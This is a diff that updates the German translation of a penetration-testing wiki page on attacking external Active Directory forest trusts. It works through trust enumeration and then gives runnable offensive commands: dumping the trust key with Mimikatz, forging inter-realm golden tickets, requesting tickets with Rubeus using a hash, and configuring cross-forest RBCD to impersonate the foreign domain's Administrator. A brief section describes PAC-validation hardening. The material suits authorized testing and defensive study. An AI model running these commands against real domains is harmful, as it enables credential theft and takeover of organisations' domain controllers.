@@ -1,12 +1,13 @@
-# Externe Forest-Domäne – OneWay (Inbound) oder bidirektional
+# <span class="translation-source-anchor" id="external-forest-domain---oneway-inbound-or-bidirectional"></span>Externe Forest-Domäne – unidirektional (eingehend) oder bidirektional
 
 {{#include ../../banners/hacktricks-training.md}}
 
-In diesem Szenario vertraut eine externe Domäne dir (oder beide vertrauen einander), sodass du eine Art Zugriff darauf erhalten kannst.
+In diesem Szenario vertraut eine externe Domäne Ihrer Domäne (oder beide vertrauen einander), sodass Sie irgendeine Art von Zugriff darauf erhalten können.
 
-## Aufzählung
+## <span class="translation-source-anchor" id="enumeration"></span>Aufzählung
 
-Zunächst musst du den **Trust** **enumerieren**:
+Zunächst müssen Sie die **Aufzählung** des **Vertrauens** durchführen:
+
 ```bash
 Get-DomainTrust
 SourceName      : a.domain.local   --> Current domain
@@ -31,7 +32,7 @@ GroupDistinguishedName  : CN=Administrators,CN=Builtin,DC=domain,DC=external
 MemberDomain            : domain.external
 MemberName              : S-1-5-21-3263068140-2042698922-2891547269-1133
 MemberDistinguishedName : CN=S-1-5-21-3263068140-2042698922-2891547269-1133,CN=ForeignSecurityPrincipals,DC=domain,
-DC=external
+                          DC=external
 
 # Get name of the principal in the current domain member of the cross-domain group
 ConvertFrom-SID S-1-5-21-3263068140-2042698922-2891547269-1133
@@ -59,44 +60,51 @@ IsDomain     : True
 # Additional trust hygiene checks (AD RSAT / AD module)
 Get-ADTrust -Identity domain.external -Properties SelectiveAuthentication,SIDFilteringQuarantined,SIDFilteringForestAware,TGTDelegation,ForestTransitive
 ```
-> `SelectiveAuthentication`/`SIDFiltering*` ermöglichen es dir, schnell zu erkennen, ob Cross-Forest-Abuse-Pfade (RBCD, SIDHistory) voraussichtlich ohne zusätzliche Voraussetzungen funktionieren.<sup>[[2]](#references)</sup>
 
-Bei der vorherigen Enumeration wurde festgestellt, dass sich der Benutzer **`crossuser`** in der Gruppe **`External Admins`** befindet, die über **Admin access** auf dem **DC der externen Domain** verfügt.
+> `SelectiveAuthentication`/`SIDFiltering*` zeigen Ihnen schnell, ob Cross-Forest-Missbrauchswege (RBCD, SIDHistory) wahrscheinlich ohne zusätzliche Voraussetzungen funktionieren.<sup>[[2]](#references)</sup>
 
-## Initial Access
+Bei der vorherigen Aufzählung wurde festgestellt, dass sich der Benutzer **`crossuser`** in der Gruppe **`External Admins`** befindet, die **Administratorzugriff** auf dem **DC der externen Domäne** hat.
 
-Wenn du keinen **besonderen** Zugriff deines Benutzers in der anderen Domain finden konntest, kannst du zur AD Methodology zurückkehren und versuchen, von einem **unprivilegierten Benutzer** aus **privesc** durchzuführen (zum Beispiel mittels Kerberoasting):
+## <span class="translation-source-anchor" id="initial-access"></span>Erster Zugriff
 
-Du kannst **Powerview functions** verwenden, um die **andere Domain** mit dem Parameter `-Domain` zu **enumerieren**, wie in:
+Wenn Sie keinen **besonderen** Zugriff Ihres Benutzers in der anderen Domäne finden **konnten** , können Sie trotzdem zur AD-Methodik zurückkehren und versuchen, Ihre Berechtigungen von einem **nicht privilegierten Benutzer auszuweiten** (zum Beispiel durch Kerberoasting):
+
+Mit **Powerview-Funktionen** können Sie die **andere Domäne** mithilfe des Parameters `-Domain` **aufzählen** , wie hier:
+
 ```bash
 Get-DomainUser -SPN -Domain domain_name.local | select SamAccountName
 ```
+
+
 {{#ref}}
 ./
 {{#endref}}
 
-## Impersonation
+## <span class="translation-source-anchor" id="impersonation"></span>Identitätswechsel
 
-### Anmelden
+### <span class="translation-source-anchor" id="logging-in"></span>Anmelden
 
-Mit einer regulären Methode und den Zugangsdaten eines Benutzers, der Zugriff auf die externe Domäne hat, solltest du darauf zugreifen können:
+Mit einer regulären Methode und den Anmeldedaten der Benutzer, die Zugriff auf die externe Domäne haben, sollten Sie auf Folgendes zugreifen können:
+
 ```bash
 Enter-PSSession -ComputerName dc.external_domain.local -Credential domain\administrator
 ```
-### Missbrauch von SID History
 
-Du könntest [**SID History**](sid-history-injection.md) auch über einen Forest Trust hinweg missbrauchen.
+### <span class="translation-source-anchor" id="sid-history-abuse"></span>Missbrauch des SID-Verlaufs
 
-Wenn ein Benutzer **von einem Forest in einen anderen migriert** wird und **SID Filtering nicht aktiviert ist**, wird es möglich, eine **SID aus dem anderen Forest hinzuzufügen**, und diese **SID** wird beim **Authentifizieren über den Trust** zum **Token des Benutzers** hinzugefügt.
+Sie können auch den [**SID-Verlauf**](sid-history-injection.md) über eine Forest-Vertrauensstellung hinweg missbrauchen.
+
+Wenn ein Benutzer **von einem Forest in einen anderen migriert** wird und **die SID-Filterung nicht aktiviert ist**, kann man **eine SID aus dem anderen Forest hinzufügen**, und diese **SID** wird bei der Authentifizierung **über die Vertrauensstellung hinweg** dem **Benutzertoken** **hinzugefügt** .
 
 > [!WARNING]
-> Zur Erinnerung: Du kannst den Signing Key mit
+> Zur Erinnerung: Sie können den Signaturschlüssel mit abrufen
 >
 > ```bash
 > Invoke-Mimikatz -Command '"lsadump::trust /patch"' -ComputerName dc.domain.local
 > ```
 
-Du könntest mit dem **vertrauenswürdigen** Schlüssel ein **TGT unter Identität** des Benutzers der aktuellen Domäne **signieren**.
+Sie könnten mit dem **vertrauenswürdigen** Schlüssel ein **TGT mit dem Identitätswechsel** des Benutzers der aktuellen Domäne **signieren** .
+
 ```bash
 # Get a TGT for the cross-domain privileged user to the other domain
 Invoke-Mimikatz -Command '"kerberos::golden /user:<username> /domain:<current domain> /SID:<current domain SID> /rc4:<trusted key> /target:<external.domain> /ticket:C:\path\save\ticket.kirbi"'
@@ -107,7 +115,9 @@ Rubeus.exe asktgs /service:cifs/dc.domain.external /domain:dc.domain.external /d
 
 # Now you have a TGS to access the CIFS service of the domain controller
 ```
-### Vollständige Benutzer-Impersonation
+
+### <span class="translation-source-anchor" id="full-way-impersonating-the-user"></span>Vollständiger Weg zum Identitätswechsel des Benutzers
+
 ```bash
 # Get a TGT of the user with cross-domain permissions
 Rubeus.exe asktgt /user:crossuser /domain:sub.domain.local /aes256:70a673fa756d60241bd74ca64498701dbb0ef9c5fa3a93fe4918910691647d80 /opsec /nowrap
@@ -121,9 +131,11 @@ Rubeus.exe asktgs /service:cifs/dc.domain.external /domain:dc.domain.external /d
 
 # Now you have a TGS to access the CIFS service of the domain controller
 ```
-### Cross-forest RBCD, wenn du ein Computerkonto im trusting forest kontrollierst (kein SID filtering / selective auth)
 
-Wenn dein foreign principal (FSP) dich in eine Gruppe bringt, die Computerobjekte im trusting forest schreiben kann (z. B. `Account Operators`, eine benutzerdefinierte provisioning group), kannst du **Resource-Based Constrained Delegation** auf einem Zielhost dieses Forests konfigurieren und dich dort als beliebiger Benutzer ausgeben:
+### <span class="translation-source-anchor" id="cross-forest-rbcd-when-you-control-a-machine-account-in-the-trusting-forest-no-sid-filtering--selective-auth"></span>Forestübergreifendes RBCD, wenn Sie ein Computerkonto im vertrauenden Forest kontrollieren (keine SID-Filterung/selektive Authentifizierung)
+
+Wenn Ihr fremder Prinzipal (FSP) Mitglied einer Gruppe ist, die Computerobjekte im vertrauenden Forest erstellen oder ändern kann (z. B. `Account Operators` oder eine benutzerdefinierte Bereitstellungsgruppe), können Sie **ressourcenbasierte eingeschränkte Delegierung** auf einem Zielhost dieses Forests konfigurieren und sich als beliebiger Benutzer dort ausgeben:
+
 ```bash
 # 1) From the trusted domain, create or compromise a machine account (MYLAB$) you control
 # 2) In the trusting forest (domain.external), set msDS-AllowedToAct on the target host for that account
@@ -134,15 +146,16 @@ Set-DomainObject victim-host$ -Set @{'msds-allowedtoactonbehalfofotheridentity'=
 # 3) Use the inter-forest TGT to perform S4U to victim-host$ and get a CIFS ticket as DA of the trusting forest
 Rubeus.exe s4u /ticket:interrealm_tgt.kirbi /impersonate:EXTERNAL\Administrator /target:victim-host.domain.external /protocol:rpc
 ```
-Dies funktioniert nur, wenn **SelectiveAuthentication deaktiviert** ist und **SID filtering** Ihre kontrollierende SID nicht entfernt. Dies ist ein schneller lateraler Pfad, der SIDHistory forging vermeidet und bei Trust-Überprüfungen oft übersehen wird.<sup>[[2]](#references)</sup>
 
-### Härtung der PAC-Validierung
+Dies funktioniert nur, wenn **SelectiveAuthentication deaktiviert ist** und die **SID-Filterung** Ihre kontrollierte SID nicht entfernt. Dies ist ein schneller lateraler Angriffspfad, der das Fälschen des SID-Verlaufs vermeidet und bei Überprüfungen von Vertrauensstellungen oft übersehen wird.<sup>[[2]](#references)</sup>
 
-Updates zur PAC-Signaturvalidierung für **CVE-2024-26248**/**CVE-2024-29056** führen eine Signaturdurchsetzung für inter-forest Tickets ein. Im **Compatibility mode** können gefälschte Inter-Realm-PAC-/SIDHistory-/S4U-Pfade auf ungepatchten DCs weiterhin funktionieren. Im **Enforcement mode** werden nicht signierte oder manipulierte PAC-Daten, die einen Forest Trust überqueren, abgewiesen, sofern Sie nicht auch über den Trust-Schlüssel des Ziel-Forests verfügen. Registry-Overrides (`PacSignatureValidationLevel`, `CrossDomainFilteringLevel`) können dies abschwächen, solange sie verfügbar bleiben.<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="pac-validation-hardening"></span>Härtung der PAC-Validierung
+
+Aktualisierungen der PAC-Signaturvalidierung für **CVE-2024-26248**/**CVE-2024-29056** erzwingen die Signierung von Tickets zwischen Forests. Im **Kompatibilitätsmodus** können gefälschte Interrealm-PAC-/SIDHistory-/S4U-Pfade auf nicht gepatchten DCs weiterhin funktionieren. Im **Erzwingungsmodus** werden nicht signierte oder manipulierte PAC-Daten, die eine Forest-Vertrauensstellung passieren, zurückgewiesen, sofern Sie nicht auch über den Schlüssel der Ziel-Forest-Vertrauensstellung verfügen. Registrierungsüberschreibungen (`PacSignatureValidationLevel`, `CrossDomainFilteringLevel`) können dies abschwächen, solange sie verfügbar sind.<sup>[[1]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="references"></span>Quellen
 
 - [1] [Microsoft KB5037754 – Änderungen an der PAC-Validierung für CVE-2024-26248 und CVE-2024-29056](https://support.microsoft.com/en-au/topic/how-to-manage-pac-validation-changes-related-to-cve-2024-26248-and-cve-2024-29056-6e661d4f-799a-4217-b948-be0a1943fef1)
-- [2] [MS-PAC-Spezifikation – Details zu SID filtering und Claims transformation](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pac/55fc19f2-55ba-4251-8a6a-103dd7c66280)
+- [2] [MS-PAC-Spezifikation – Details zur SID-Filterung und zur Transformation von Ansprüchen](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-pac/55fc19f2-55ba-4251-8a6a-103dd7c66280)
 
 {{#include ../../banners/hacktricks-training.md}}
